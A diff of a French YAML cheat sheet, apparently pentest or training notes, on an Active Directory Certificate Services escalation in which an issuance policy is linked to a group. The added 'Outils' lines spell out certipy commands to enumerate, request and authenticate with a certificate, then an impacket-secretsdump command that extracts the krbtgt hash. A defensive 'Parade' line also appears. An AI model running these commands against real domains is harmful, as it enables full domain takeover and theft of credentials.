@@ -46,5 +46,7 @@ sections:
       - "**Parade** : supprimer les liaisons inutiles, resserrer les droits d'inscription du modèle."
   - titre: Outils
     points:
-      - "`certipy find` liste les politiques d'émission et leurs groupes liés."
-      - "`certipy req -ca REDFISH-CA -template ModeleLie -dc-ip 10.0.0.10` puis PKINIT."
+
+      - "`certipy find -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -text -stdout` — politiques d'émission (`msPKI-Certificate-Policy`) et leur `msDS-OIDToGroupLink`."
+      - "`certipy req -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template ModeleLie` — le certificat est demandé **pour soi-même** ; `certipy auth -pfx utilisateur.pfx -dc-ip 10.0.0.10` puis `export KRB5CCNAME=utilisateur.ccache`."
+      - "Le PAC du ticket porte le groupe lié : si ce groupe sait répliquer, `impacket-secretsdump -k -no-pass -just-dc-user krbtgt 'domaine.lab/utilisateur@dc01.domaine.lab'`."
